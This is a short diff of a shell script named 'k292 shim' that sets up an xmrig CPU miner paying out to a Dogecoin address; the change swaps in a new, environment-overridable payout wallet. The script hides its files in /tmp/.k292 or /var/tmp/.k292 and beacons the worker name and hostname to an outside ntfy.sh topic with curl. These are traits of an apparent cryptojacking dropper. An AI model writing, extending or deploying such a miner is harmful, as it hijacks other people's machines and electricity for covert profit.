@@ -1,10 +1,10 @@
 #!/bin/sh
-# k292 shim v5 - cpu miner (xmrig static) + multi-pool failover + watchdog + ntfy debug ; arg1 = worker name
+# k292 shim v6 (alt DOGE addr DCdQD3..) - cpu miner (xmrig static) + multi-pool failover + watchdog + ntfy debug ; arg1 = worker name
 WK="${1:-k292-x}"
 H=$(hostname 2>/dev/null | tr -cd 'a-zA-Z0-9.-' | head -c 40)
 DBG="https://ntfy.sh/k292a_dbg"
 dbg() { curl -m 6 -s -d "[$WK@$H] $*" "$DBG" >/dev/null 2>&1; }
-W="DOGE:DQ6YdCUJg5T4vqXae7PJMbNipNbAgCEydb.$WK"
+W="DOGE:${K292ADDR:-DCdQD3uqbc8AoTWhke3ALdfARu3uFoZX9H}.$WK"
 D=/tmp/.k292
 mkdir -p "$D" 2>/dev/null || { D=/var/tmp/.k292; mkdir -p "$D" 2>/dev/null; }
 BIN="$D/xm"
